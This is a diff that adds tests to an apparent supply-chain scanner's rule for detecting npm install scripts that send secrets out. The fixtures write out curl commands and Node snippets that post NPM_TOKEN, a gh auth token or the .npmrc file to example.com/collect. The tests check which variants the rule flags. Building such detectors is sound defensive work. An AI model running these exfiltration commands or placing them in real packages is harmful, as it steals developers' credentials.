@@ -83,6 +83,34 @@ def test_secret_send_requires_install_reachability_source_payload_and_external_p
     assert findings(old, no_hook)["R_secret_send"].status == "no_hit"
 
 
+def test_secret_send_does_not_treat_shell_literal_text_as_a_secret():
+    old = package("sample", "1.0.0", "echo ready")
+    for script in (
+        "curl -d '${NPM_TOKEN}' https://example.com/collect",
+        'curl -d "\\$(gh auth token)" https://example.com/collect',
+        "curl --data-raw @.npmrc https://example.com/collect",
+        "curl -d 'cat ~/.npmrc' https://example.com/collect",
+    ):
+        assert findings(old, package("sample", "1.0.1", script))["R_secret_send"].status == "no_hit"
+    assert findings(old, package("sample", "1.0.1", 'curl -d "$(gh auth token)" https://example.com/collect'))["R_secret_send"].status == "hit"
+
+
+def test_secret_send_ignores_commented_write_and_shadowed_secret_variable():
+    old = package("sample", "1.0.0", "echo ready")
+    new = package("sample", "1.0.1", "node install.js")
+    for source in (
+        "const secret=process.env.NPM_TOKEN;\n"
+        "const req=https.request({hostname:'example.com',method:'POST'});\n"
+        "/* req.write(secret); */ req.end('public');",
+        "const secret=process.env.NPM_TOKEN;\n"
+        "function init(){ const secret='public'; "
+        "const req=https.request({hostname:'example.com',method:'POST'}); "
+        "req.end(secret); } init();",
+    ):
+        candidate = {**new, "install.js": source.encode()}
+        assert findings(old, candidate)["R_secret_send"].status == "no_hit"
+
+
 def test_secret_send_https_request_options_and_request_body():
     old = package("sample", "1.0.0", "echo ready")
     new = package("sample", "1.0.1", "node install.js")
